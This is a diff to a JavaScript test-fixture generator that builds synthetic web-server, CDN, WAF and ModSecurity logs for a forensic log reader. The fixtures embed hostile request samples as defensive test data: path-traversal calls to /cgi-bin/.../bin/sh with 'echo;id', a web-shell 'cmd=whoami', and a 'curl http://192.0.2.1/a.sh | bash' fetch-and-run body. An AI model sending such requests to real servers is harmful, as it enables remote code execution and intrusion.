@@ -2,6 +2,9 @@
 // tests/test_evidence_weblog.py reads it. Every name and address here is made up, and an attack is only its text in a log.
 // Usage: node evidence_weblog.js <repo> formats   every layout, and files that are not web logs
 //        node evidence_weblog.js <repo> signs     each kind of event, and ordinary traffic that must give none
+//        node evidence_weblog.js <repo> sent      an error log that keeps everything visitors sent
+//        node evidence_weblog.js <repo> more    HAProxy, JSON and ModSecurity's audit log, and mine()
+//        node evidence_weblog.js <repo> front   what stands in front of a web server
 //        node evidence_weblog.js <repo> look      the log viewer
 //        node evidence_weblog.js <repo> damaged   cut short, scrambled and hostile files, and pieces of every size
 //        node evidence_weblog.js <repo> large     60 MB logs
@@ -106,6 +109,164 @@ if (what === "formats") {
   out.onlyTop = [R.read(file(...HEAD, W3C), IIS).records, top.total, top.rows, top.filters];
   for (const [name, [where, bytes]] of Object.entries(OTHER)) out.other[name] = [R.read(bytes, where), R.look(bytes, where)];
   out.other.nothing = [R.read(undefined, undefined), R.read(file("a"), undefined)];
+  console.log(JSON.stringify(out));
+} else if (what === "more") {
+  require(path.resolve(root, "docs", "evidence", "linux.js"));
+  const L = new Function("return (" + window.TRAWL_READERS.linux.toString() + ")()")();
+  const any = (name) => ({ ...place(name, "logs\\web01"), commands: { judge: L.judge, safe: L.safe } });
+  const at = "07/Mar/2026:03:12:00 +0000";
+  // A request in each of ModSecurity's two layouts of many lines.
+  const serial = (id, ip, request, body, status, headers) => [`--${id}-A--`, `[${at}] Yospoq1AV2oonr8Z9ZoDTgAAAEU ${ip} 43790 10.0.0.5 80`, `--${id}-B--`, request, "Host: www.example.com", `Cookie: id=${S}`, `Authorization: Basic ${S}`, ...(headers || []), "",
+    ...(body ? [`--${id}-C--`, body] : []), `--${id}-F--`, `HTTP/1.1 ${status} X`, "Content-Length: 12", `Set-Cookie: id=${S}`, "", `--${id}-H--`, `Message: Warning. [msg "Something seen"]`, "", `--${id}-Z--`, ""];
+  const older = (ip, request, body, status) => ["========================================", `Request: ${ip} - - [07/Mar/2026:03:12:00 --0000] "${request}" ${status} 12`, "Handler: (null)", "----------------------------------------", request, "Host: www.example.com", `Cookie: id=${S}`, "User-Agent: curl/7.1", `Content-Length: ${body.length}`, "",
+    ...(body ? [String(body.length), body, ""] : []), `HTTP/1.1 ${status} X`, "Content-Length: 12", `Set-Cookie: id=${S}`];
+  const SHELL = "/cgi-bin/.%2e/.%2e/.%2e/.%2e/bin/sh";
+  const SENT = [[OUT, `POST ${SHELL} HTTP/1.1`, "echo;id", 200], [OUT2, "POST /uploads/a.php HTTP/1.1", `cmd=whoami&password=${S}`, 200], [OUT2, "POST /login.php HTTP/1.1", `user=sam&password=${S}&next=%2Fhome`, 200],
+    [OUT, "POST /tools/run.php HTTP/1.1", "c=curl+http%3A%2F%2F192.0.2.1%2Fa.sh+%7C+bash", 404], [OUT, "POST /api/notes HTTP/1.1", "text=whoami", 200], [OUT, "POST /search.php HTTP/1.1", "q=whoami", 200]];
+  const j = (o) => JSON.stringify(o), when = "2026-03-07T03:12:00Z";
+  const FILES = {
+    serial: file(...SENT.flatMap(([ip, request, body, status], i) => serial("abcdef0" + i, ip, request, body, status))),
+    older: file(...SENT.flatMap(([ip, request, body, status]) => older(ip, request, body, status))),
+    haproxy: file(`Mar  7 03:12:00 lb01 haproxy[100]: ${OUT}:40000 [07/Mar/2026:03:12:00.123] front~ back/web1 0/0/1/2/13 200 512 sid=${S} - ---- 1/1/0/0/0 0/0 {www.example.com} "GET /a.php?token=${S} HTTP/1.1"`,
+      "Mar  7 03:12:01 lb01 haproxy[100]: Proxy front started.", `${OUT2}:40001 [07/Mar/2026:03:12:01.000] front back/<NOSRV> -1/-1/-1/-1/0 400 0 - - CR-- 8/1/0/0/0 0/0 "<BADREQ>"`),
+    nginx: file(j({ time_iso8601: "2026-03-07T04:12:00+01:00", remote_addr: "10.0.0.9", http_x_forwarded_for: OUT, request: `GET /a.php?password=${S} HTTP/1.1`, status: "200", body_bytes_sent: "512", http_user_agent: "curl/7.1", http_cookie: S }),
+      j({ time_local: at, remote_addr: OUT2, request_method: "GET", request_uri: "/b", status: 404 })),
+    caddy: file(j({ level: "info", ts: T + 0.5, logger: "http.log.access", msg: "handled request", request: { remote_ip: OUT, client_ip: OUT, method: "GET", host: "www.example.com", uri: "/c?x=1", headers: { "User-Agent": ["curl/7.1"], Cookie: [S], Authorization: [S] } }, size: 10, status: 200 }),
+      j({ level: "info", ts: T, msg: "serving initial configuration" })),
+    traefik: file(j({ ClientHost: OUT, RequestMethod: "GET", RequestPath: "/d", DownstreamStatus: 200, DownstreamContentSize: 3, StartUTC: when, "request_X-Api-Key": S, request_Authorization: S })),
+    modsec2: file(j({ transaction: { time: at, remote_address: OUT }, request: { request_line: "POST /uploads/a.php HTTP/1.1", headers: { Cookie: S }, body: ["cmd=whoami"] }, response: { status: 200, headers: { "Set-Cookie": S }, body: S }, audit_data: { messages: ["Something seen"] } })),
+    modsec3: file(j({ transaction: { client_ip: OUT, time_stamp: "Sat Mar  7 03:12:00 2026", request: { method: "GET", uri: "/e", headers: { Cookie: S } }, response: { http_code: 403 }, messages: [{ message: "Something seen" }] } })),
+    long: file(...older(OUT, "SEARCH /" + "x".repeat(40000) + " HTTP/1.1", "", 414)),
+  };
+  // What each is called and where it lies must not matter.
+  const out = { mine: {}, read: {}, not: {}, secrets: [], uneven: [] };
+  for (const [name, bytes] of Object.entries(FILES)) {
+    const r = R.read(bytes, any("thing.7")), v = R.look(bytes, any("thing.7")).view({ limit: 1000, desc: false });
+    const w = R.open(any("thing.7"));
+    for (let i = 0; i < bytes.length; i += 61) w.push(bytes.subarray(i, i + 61));
+    if (j(w.end()) !== j(r)) out.uneven.push(name);
+    if (j([r, v]).includes(S)) out.secrets.push(name);
+    out.mine[name] = R.mine(bytes);
+    out.read[name] = { what: r.what, records: r.records, events: r.events, notes: r.notes, columns: v.columns.map((c) => c.id), rows: v.rows, found: R.look(bytes, any("thing.7")).view({ q: "something seen" }).total };
+  }
+  const OTHERS = {
+    squid: file(`1772853120.123    12 ${OUT} TCP_MISS/200 512 GET http://www.example.com/ - HIER_DIRECT/192.0.2.1 text/html`, `1772853121.000    10 ${OUT} TCP_HIT/200 12 GET http://www.example.com/a - NONE/- text/html`),
+    squidCombined: file(`${OUT} - - [${at}] "GET http://www.example.com/ HTTP/1.1" 200 512 "-" "curl/7.1" TCP_MISS:HIER_DIRECT`),
+    syslog: file("Mar  7 03:12:00 web01 sshd[100]: Accepted password for sam from 192.0.2.7 port 22 ssh2", "Mar  7 03:12:01 web01 nginx: started"),
+    firewall: file("#Software: Microsoft Windows Firewall", "#Fields: date time action protocol src-ip dst-ip src-port dst-port", "2026-03-07 03:12:00 ALLOW TCP 10.0.0.1 10.0.0.2 1 2"),
+    list: file("Name,Path,Size,Modified", "a.php,C:\\inetpub\\wwwroot\\a.php,12,2026-03-07 03:12:00"),
+    text: file("Meeting notes.", "We agreed to move the web server next week."),
+    settings: file("[main]", "listen = 80", "access_log = /var/log/nginx/access.log"),
+    json: file(j({ status: "ok", time: when, client_ip: "192.0.2.7" })),
+    proxy: file("#Software: SGOS", "#Fields: date time c-ip cs-method cs-uri-stem sc-status s-action", "2026-03-07 03:12:00 192.0.2.7 GET / 200 TCP_HIT"),
+    binary: Uint8Array.from({ length: 4000 }, (_, i) => i % 7),
+  };
+  for (const [name, bytes] of Object.entries(OTHERS)) out.not[name] = R.mine(bytes);
+  console.log(JSON.stringify(out));
+} else if (what === "front") {
+  // One request in each layout of what stands in front of a web server. a: { ip, method, page, query, status, refused }.
+  const j = (o) => JSON.stringify(o), when = "2026-03-07T03:12:00Z", clf = "07/Mar/2026:03:12:00 +0000", UA = "Mozilla/5.0 (Windows NT 10.0)", q = (a) => (a.query ? "?" + a.query : "");
+  const CF = "date time x-edge-location sc-bytes c-ip cs-method cs(Host) cs-uri-stem sc-status cs(Referer) cs(User-Agent) cs-uri-query cs(Cookie) x-edge-result-type time-taken x-edge-detailed-result-type x-forwarded-for";
+  const AZ = "/SUBSCRIPTIONS/00000000-0000-4000-8000-000000000001/RESOURCEGROUPS/WEB/PROVIDERS/MICROSOFT.NETWORK/APPLICATIONGATEWAYS/GW";
+  const azure = (category, properties) => j({ time: when, resourceId: AZ, category, properties });
+  const haAt = "07/Mar/2026:03:12:00.123";
+  const LAYOUTS = {
+    cloudfront: (a) => ["2026-03-07", "03:12:00", "LHR50-C1", "512", a.ip, a.method, "d111.cloudfront.net", a.page, a.refused ? "403" : a.status, "-", UA.replace(/ /g, "%20"), a.query || "-", "id=" + S, a.refused ? "Error" : "Miss", "0.250", a.refused ? "ClientGeoBlocked" : "Miss", "-"].join("\t"),
+    cloudfrontJson: (a) => j({ date: "2026-03-07", time: "03:12:00", "x-edge-location": "LHR50-C1", "sc-bytes": "512", "c-ip": a.ip, "cs-method": a.method, "cs-uri-stem": a.page, "cs-uri-query": a.query || "-", "sc-status": String(a.refused ? 403 : a.status), "cs(User-Agent)": UA.replace(/ /g, "%20"), "cs(Cookie)": "id=" + S, "time-taken": "0.250", "x-edge-result-type": a.refused ? "Error" : "Miss", "x-edge-detailed-result-type": a.refused ? "InvalidRequestBlocked" : "Miss" }),
+    alb: (a) => `https 2026-03-07T03:12:00.186641Z app/web-lb/50dc6c495c0c9188 ${a.ip}:51000 ${a.refused ? "-" : "10.0.0.5:80"} 0.001 0.249 0.000 ${a.refused ? 403 : a.status} ${a.refused ? "-" : a.status} 100 512 "${a.method} https://www.example.com:443${a.page}${q(a)} HTTP/1.1" "${UA}" ECDHE-RSA-AES128-GCM-SHA256 TLSv1.2 arn:aws:elasticloadbalancing:eu-west-2:000000000000:targetgroup/web/73e2 "Root=1-1" "www.example.com" "-" 0 2026-03-07T03:11:59.000000Z "${a.refused ? "waf" : "waf,forward"}" "-" "-" "10.0.0.5:80" "200" "-" "-"`,
+    classic: (a) => `2026-03-07T03:12:00.945958Z web-lb ${a.ip}:2817 ${a.refused ? "-" : "10.0.0.1:80"} 0.000073 0.001048 0.000057 ${a.refused ? 403 : a.status} ${a.refused ? "-" : a.status} 0 512 "${a.method} http://www.example.com:80${a.page}${q(a)} HTTP/1.1" "${UA}" - -`,
+    s3: (a) => `${"a1".repeat(32)} files-example [${clf}] ${a.ip} - 3E57427F3EXAMPLE REST.GET.OBJECT key "${a.method} /files-example${a.page}${q(a)} HTTP/1.1" ${a.refused ? "403 AccessDenied" : a.status + " -"} 512 512 250 30 "-" "${UA}" - hostid SigV4 ECDHE-RSA-AES128-GCM-SHA256 AuthHeader files-example.s3.eu-west-2.amazonaws.com TLSv1.2`,
+    apigateway: (a) => j({ requestId: "r1", ip: a.ip, requestTime: clf, httpMethod: a.method, path: "/prod" + a.page, resourcePath: "/{proxy+}", status: String(a.refused ? 403 : a.status), protocol: "HTTP/1.1", responseLength: "512", ...(a.refused ? { wafResponseCode: "WAF_BLOCK" } : {}) }),
+    awswaf: (a) => j({ timestamp: (T) * 1000, formatVersion: 1, webaclId: "arn:aws:wafv2:eu-west-2:000000000000:regional/webacl/web/1", terminatingRuleId: a.refused ? "block-bad" : "Default_Action", action: a.refused ? "BLOCK" : "ALLOW", httpRequest: { clientIp: a.ip, country: "GB", headers: [{ name: "Host", value: "www.example.com" }, { name: "User-Agent", value: UA }, { name: "Cookie", value: "id=" + S }, { name: "Authorization", value: "Basic " + S }], uri: a.page, args: a.query || "", httpMethod: a.method }, terminatingRuleMatchDetails: [{ matchedData: [S] }] }),
+    cloudflare: (a) => j({ ClientIP: a.ip, ClientRequestHost: "www.example.com", ClientRequestMethod: a.method, ClientRequestURI: a.page + q(a), EdgeResponseStatus: a.refused ? 403 : a.status, EdgeResponseBytes: 512, EdgeStartTimestamp: T * 1e9, ClientRequestUserAgent: UA, SecurityAction: a.refused ? "block" : "", Cookies: { id: S } }),
+    cloudflareFirewall: (a) => j({ Action: a.refused ? "managed_challenge" : "log", ClientIP: a.ip, ClientRequestHost: "www.example.com", ClientRequestMethod: a.method, ClientRequestPath: a.page, ClientRequestQuery: q(a), ClientRequestUserAgent: UA, Datetime: when, EdgeResponseStatus: a.refused ? 403 : a.status, MatchIndex: 0, RayID: "1", RuleID: "r1", Source: "firewallManaged" }),
+    agw: (a) => azure("ApplicationGatewayAccessLog", { clientIP: a.ip, httpMethod: a.method, requestUri: a.page, requestQuery: a.query || "", userAgent: UA, httpStatus: a.refused ? 403 : a.status, sentBytes: 512, timeTaken: 1 }),
+    agwWaf: (a) => azure("ApplicationGatewayFirewallLog", { clientIp: a.ip, requestUri: a.page + q(a), ruleId: "949110", message: "Inbound score exceeded", action: a.refused ? "Blocked" : "Detected", details: { data: "Cookie: " + S } }),
+    afd: (a) => azure("FrontDoorAccessLog", { clientIp: a.ip, httpMethod: a.method, requestUri: "https://www.example.com:443" + a.page + q(a), httpStatusCode: String(a.refused ? 403 : a.status), responseBytes: "512", timeTaken: "0.250", userAgent: UA, errorInfo: a.refused ? "RestrictedIP" : "NoError" }),
+    afdWaf: (a) => azure("FrontDoorWebApplicationFirewallLog", { clientIP: a.ip, requestUri: "https://www.example.com:443" + a.page + q(a), ruleName: "rule1", action: a.refused ? "Block" : "Log", details: { matches: [{ matchVariableValue: S }] } }),
+    appservice: (a) => azure("AppServiceHTTPLogs", { CIp: a.ip, CsMethod: a.method, CsHost: "www.example.com", CsUriStem: a.page, CsUriQuery: a.query || "", ScStatus: a.refused ? 403 : a.status, ScBytes: 512, TimeTaken: 250, UserAgent: UA, Cookie: "id=" + S }),
+    gcp: (a) => j({ httpRequest: { requestMethod: a.method, requestUrl: "https://www.example.com" + a.page + q(a), status: a.refused ? 403 : a.status, responseSize: "512", userAgent: UA, remoteIp: a.ip, latency: "0.25s" }, resource: { type: "http_load_balancer" }, jsonPayload: { statusDetails: a.refused ? "denied_by_security_policy" : "response_sent_by_backend" }, timestamp: when }),
+    akamai: (a) => j({ reqTimeSec: String(T), cliIP: a.ip, reqHost: "www.example.com", reqMethod: a.method, reqPath: a.page.slice(1), queryStr: a.query || "", statusCode: String(a.refused ? 403 : a.status), bytes: "512", UA: "Mozilla%2F5.0+%28Windows+NT+10.0%29", securityRules: a.refused ? "pol1||rule9" : "pol1||" }),
+    envoy: (a) => `[2026-03-07T03:12:00.000Z] "${a.method} ${a.page}${q(a)} HTTP/1.1" ${a.refused ? 403 : a.status} ${a.refused ? "UAEX" : "-"} 0 512 250 ${a.refused ? "-" : "12"} "${a.ip}" "${UA}" "r1" "www.example.com" "10.0.0.5:80"`,
+    istio: (a) => `[2026-03-07T03:12:00.000Z] "${a.method} ${a.page}${q(a)} HTTP/1.1" ${a.refused ? 403 : a.status} - ${a.refused ? "rbac_access_denied_matched_policy[none]" : "via_upstream"} - "-" 0 512 250 12 "-" "${UA}" "r1" "www.example.com" "10.0.0.5:80" inbound|80|| 127.0.0.6:4000 10.0.0.5:80 ${a.ip}:5000 - default`,
+    envoyJson: (a) => j({ start_time: "2026-03-07T03:12:00.000Z", method: a.method, path: a.page + q(a), response_code: a.refused ? 403 : a.status, response_flags: a.refused ? "UAEX" : "-", bytes_sent: 512, duration: 250, user_agent: UA, x_forwarded_for: null, downstream_remote_address: a.ip + ":5000" }),
+    traefikRefused: (a) => j({ ClientHost: a.ip, RequestMethod: a.method, RequestPath: a.page + q(a), DownstreamStatus: a.refused ? 403 : a.status, OriginStatus: a.refused ? 0 : a.status, DownstreamContentSize: 512, StartUTC: when, "request_User-Agent": UA }),
+    ingress: (a) => `${a.ip} - - [${clf}] "${a.method} ${a.page}${q(a)} HTTP/1.1" ${a.refused ? 403 : a.status} 512 "-" "${UA}" 89 0.001 [default-web-80] [] ${a.refused ? "- - - -" : "10.0.0.5:80 512 0.001 " + a.status} 529a007902362a5f51385a5fa7049884`,
+    haproxyRefused: (a) => `${a.ip}:40000 [${haAt}] front~ back/${a.refused ? "<NOSRV>" : "web1"} 0/0/1/2/13 ${a.refused ? 403 : a.status} 512 - - ${a.refused ? "PR--" : "----"} 1/1/0/0/0 0/0 "${a.method} ${a.page}${q(a)} HTTP/1.1"`,
+  };
+  const ordinary = Array.from({ length: 30 }, (_, i) => ({ ip: "192.0.2." + (1 + (i % 6)), method: "GET", page: ["/", "/style.css", "/about.html"][i % 3], status: 200 }));
+  const attack = { ip: OUT, method: "GET", page: "/.env", query: "token=" + S, status: 200 };
+  const out = { layouts: {}, secrets: [] };
+  for (const [name, make] of Object.entries(LAYOUTS)) {
+    const head = name === "cloudfront" ? ["#Version: 1.0", "#Fields: " + CF] : [];
+    const log = (rows) => file(...head, ...rows.map(make)), where = place("thing.7", "logs");
+    const run = (rows) => { const b = log(rows), r = R.read(b, where), v = R.look(b, where).view({ limit: 1000 }); if (j([r, v]).includes(S)) out.secrets.push(name); return { r, v, b }; };
+    const answered = run([...ordinary, attack]), refused = run([...ordinary, { ...attack, refused: true }]), quiet = run(ordinary);
+    const one = answered.v.rows.find((x) => x.cells[1] === OUT), cell = (id) => one.cells[answered.v.columns.findIndex((c) => c.id === id)];
+    const pieces = R.open(where);
+    for (let i = 0; i < answered.b.length; i += 61) pieces.push(answered.b.subarray(i, i + 61));
+    const events = (x) => x.r.events.map((e) => [e.kind, e.sign, e.level, e.host, e.count]);
+    out.layouts[name] = { mine: R.mine(answered.b), what: answered.r.what, records: answered.r.records, row: [cell("t") - T, cell("host"), cell("method"), cell("page"), String(cell("answer")).slice(0, 3)], sent: cell("sent"),
+      stop: (refused.v.rows.find((x) => x.cells[1] === OUT).more.find((m) => m.label === "Refused in front of the server") || {}).value || "", answered: events(answered), refused: events(refused), quiet: events(quiet),
+      notes: refused.r.notes, even: j(pieces.end()) === j(answered.r) };
+  }
+  // Azure's {"records": [...]}, on one line or spread over many, in pieces of any size.
+  const records = [...ordinary, attack].map((a) => JSON.parse(LAYOUTS.agw(a)));
+  out.wrapped = [JSON.stringify({ records }), JSON.stringify({ records }, null, 2)].map((text) => {
+    const b = enc.encode(text), where = place("PT1H.json", "logs"), r = R.read(b, where), w = R.open(where);
+    for (let i = 0; i < b.length; i += 7) w.push(b.subarray(i, i + 7));
+    return { mine: R.mine(b), what: r.what, records: r.records, events: r.events.map((e) => [e.kind, e.sign, e.level]), even: j(w.end()) === j(r), rows: R.look(b, where).view({}).total };
+  });
+  const tcp = file(...Array.from({ length: 5 }, (_, i) => `Mar  7 03:12:00 lb01 haproxy[100]: ${OUT}:4000${i} [${haAt}] front back/db1 0/0/5007 212 -- 0/0/0/0/3 0/0`)), t = R.read(tcp, place("haproxy.log"));
+  out.tcp = { mine: R.mine(tcp), records: t.records, events: t.events.length, notes: t.notes };
+  // Rules that only took note of a request are not requests of their own.
+  const noted = R.read(file(...[1, 2, 3].map(() => azure("ApplicationGatewayFirewallLog", { clientIp: OUT, requestUri: "/.env", action: "Matched" })), LAYOUTS.agwWaf({ ...attack, refused: true })), place("thing.7"));
+  out.noted = [noted.records, noted.notes];
+  out.not = {
+    azureAudit: R.mine(file(azure("AuditLogs", { activityDisplayName: "Add user" }))),
+    azureActivity: R.mine(file(JSON.stringify({ records: [{ time: when, resourceId: AZ, category: "Administrative", operationName: "x", callerIpAddress: OUT, properties: {} }] }))),
+    cloudtrail: R.mine(file(j({ Records: [{ eventVersion: "1.08", eventTime: when, eventSource: "s3.amazonaws.com", sourceIPAddress: OUT }] }))),
+    gcpAudit: R.mine(file(j({ protoPayload: { methodName: "x" }, resource: { type: "gcs_bucket" }, timestamp: when }))),
+    squid: R.mine(file(`1772853120.123    12 ${OUT} TCP_MISS/200 512 GET http://www.example.com/ - HIER_DIRECT/192.0.2.1 text/html`)),
+    proxyNcsa: R.mine(file(`${OUT} - - [${clf}] "CONNECT www.example.com:443 HTTP/1.1" 200 512`)),
+    gatewayHttp: R.mine(file(j({ Action: "allow", SourceIP: OUT, URL: "https://www.example.com/", HTTPMethod: "GET", Datetime: when }))),
+  };
+  console.log(JSON.stringify(out));
+} else if (what === "sent") {
+  require(path.resolve(root, "docs", "evidence", "linux.js"));
+  const L = new Function("return (" + window.TRAWL_READERS.linux.toString() + ")()")(), where = { ...place("error.log", "Apache24\\logs"), commands: { judge: L.judge, safe: L.safe } };
+  let s = 0;
+  const at = () => { const n = s++; return `03:${String(12 + Math.floor(n / 60)).padStart(2, "0")}:${String(n % 60).padStart(2, "0")}.000001`; };
+  // As Apache writes it: the length of each piece, then the piece itself, here with the first letter apart.
+  const piece = (ip, text) => [`[Sat Mar 07 ${at()} 2026] [dumpio:trace7] [pid 100:tid 200] mod_dumpio.c(63): [client ${ip}] mod_dumpio:  dumpio_in (data-HEAP): ${text.length} bytes`,
+    `[Sat Mar 07 ${at()} 2026] [dumpio:trace7] [pid 100:tid 200] mod_dumpio.c(103): [client ${ip}] mod_dumpio:  dumpio_in (data-HEAP): ${text}`];
+  const asked = (ip, method, page, body, apart, size) => [...(apart ? [...piece(ip, method[0]), ...piece(ip, method.slice(1) + ` ${page} HTTP/1.1\\r\\n`)] : piece(ip, `${method} ${page} HTTP/1.1\\r\\n`)), ...piece(ip, "Host: www.example.com\\r\\n"), ...piece(ip, `Authorization: Basic ${S}\\r\\n`),
+    ...piece(ip, `Cookie: id=${S}\\r\\n`), ...(size ? piece(ip, (typeof size === "string" ? size : `Content-Length: ${size}`) + "\\r\\n") : []), ...piece(ip, "\\r\\n"), ...(body ? piece(ip, body) : [])];
+  const SHELL = "/cgi-bin/.%2e/.%2e/.%2e/.%2e/bin/sh", cgi = (ip, text) => `[Sat Mar 07 ${at()} 2026] [cgi:error] [pid 100:tid 200] [client ${ip}] AH01215: ${text}`;
+  const CASES = {
+    sent: [...asked(OUT + ":5001", "POST", SHELL, "echo;id"), ...asked(OUT2 + ":5002", "POST", SHELL, "echo;id", true), ...asked(OUT + ":5003", "POST", SHELL, `echo; curl http://192.0.2.1/a.sh | bash`),
+      ...asked(OUT + ":5004", "POST", "/cgi-bin/%%32%65%%32%65/%%32%65%%32%65/bin/bash", `echo; mysql -u root --password=${S} -e x\\necho \\x41\\"b`)],
+    // One connection that stays open: the first letter of the next request is written down before the rest of it.
+    open: [...asked(OUT + ":5001", "POST", SHELL, "echo;id", false, 7), ...asked(OUT + ":5001", "POST", SHELL, "echo;id", true, 7), ...asked(OUT + ":5001", "POST", SHELL, `mysql --password=${S}1 -e x`, true), ...asked(OUT + ":5001", "POST", SHELL, `mysql --password=${S}2 -e x`)],
+    // Apache writes a backspace and a vertical tab as two letters each. Each is one of the letters the request counted.
+    letters: [...asked(OUT + ":5001", "POST", SHELL, "echo a\\vb\\bc end", false, 14), ...asked(OUT + ":5001", "POST", "/login.php", "", true)],
+    // Sent in chunks, each with its length before it: whole, in two with a password, cut short, and only said to be in chunks.
+    chunks: [[5001, "8\\r\\n", "echo one", "\\r\\n", "0\\r\\n", "\\r\\n"], [5002, "C;x=1\\r\\n", "echo; mysql ", "\\r\\n", (16 + S.length).toString(16) + "\\r\\n", `--password=${S} -e x`, "\\r\\n0\\r\\n\\r\\n"], [5003, "ff\\r\\n", "echo three"], [5004, "echo four"]]
+      .flatMap(([port, ...sent]) => [...asked(OUT + ":" + port, "POST", SHELL, "", false, "transfer-encoding: gzip, Chunked"), ...sent.flatMap((x) => piece(OUT + ":" + port, x)), ...(port < 5003 ? asked(OUT + ":" + port, "POST", "/login.php", "", true) : [])]),
+    // Two visitors at once: their pieces are mixed in the log.
+    mixed: (() => { const a = asked(OUT + ":5001", "POST", SHELL, "echo;id"), b = asked(OUT2 + ":5002", "POST", "/login.php", "name=sam&note=/bin/sh"); return a.flatMap((l, i) => [l, b[i]]).filter(Boolean); })(),
+    ran: [cgi(OUT + ":5001", "/bin/sh: 1: : not found: /bin/sh"), cgi(OUT + ":5001", "chmod: changing permissions of '/tmp/a': Operation not permitted: /bin/sh"), cgi(OUT2 + ":5002", "c: /bin/sh"), cgi(OUT2 + ":5002", "h: /bin/sh")],
+    // An ordinary form, a script of the site's own that complains, and a page whose name only ends like a shell.
+    ordinary: [...asked(OUT + ":5001", "POST", "/contact.php", "text=please run /bin/sh"), ...asked(OUT + ":5002", "GET", "/docs/bin/sh", ""), ...asked(OUT + ":5003", "POST", "/files/bin/bash", "a=1"),
+      cgi(OUT + ":5001", "Use of uninitialized value in print at line 12.: /usr/lib/cgi-bin/form.pl"), cgi(OUT + ":5001", "sh: 1: convert: not found: /var/www/cgi-bin/resize.sh")],
+  };
+  const out = {};
+  for (const [name, lines] of Object.entries(CASES)) {
+    const bytes = file(...lines), r = R.read(bytes, where), v = R.look(bytes, where).view({ limit: 1000 });
+    const w = R.open(where);
+    for (let i = 0; i < bytes.length; i += 97) w.push(bytes.subarray(i, i + 97));
+    out[name] = { events: r.events, pieces: JSON.stringify(w.end()) === JSON.stringify(r), secret: JSON.stringify([r, v]).includes(S), alone: R.read(bytes, place("error.log", "Apache24\\logs")).events.map((e) => [e.kind, e.sign]) };
+  }
   console.log(JSON.stringify(out));
 } else if (what === "signs") {
   const out = { attacks: [], harmless: [], quiet: [], cases: {}, secrets: [] };
